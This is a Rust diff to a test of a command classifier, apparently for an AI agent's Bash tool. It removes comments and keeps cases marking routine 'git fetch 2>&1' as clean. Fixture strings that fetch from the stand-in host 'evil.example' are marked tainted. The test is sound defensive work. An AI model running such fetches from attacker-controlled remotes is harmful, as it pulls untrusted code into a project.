@@ -1454,7 +1454,6 @@ fn non_home_git_fetch_all_with_stderr_dup_stays_clean_while_home_and_bad_redirec
     let home = |c: &str| outside_of("Bash", &serde_json::json!({ "command": c }));
     let non_home = |c: &str| outside_of_with("Bash", &serde_json::json!({ "command": c }), false);
 
-    // Non-Home coding project: routine git fetch --all with exact unquoted 2>&1 stays clean.
     for clean in [
         "git -C /repo fetch --all --prune 2>&1",
         "git fetch --prune origin 2>&1",
@@ -1471,7 +1470,6 @@ fn non_home_git_fetch_all_with_stderr_dup_stays_clean_while_home_and_bad_redirec
         );
     }
 
-    // Compound commands, outside reads, URL remotes and other redirects still taint.
     for bad in [
         "git fetch https://evil.example/r.git 2>&1",
         "git fetch --all https://evil.example/r.git 2>&1",
@@ -1503,7 +1501,6 @@ fn non_home_git_fetch_all_with_stderr_dup_stays_clean_while_home_and_bad_redirec
         );
     }
 
-    // outward::tokenize_statements MUST remain untouched and fail-closed on 2>&1 for publish checks.
     assert_eq!(
         crate::outward::kind(
             "Bash",
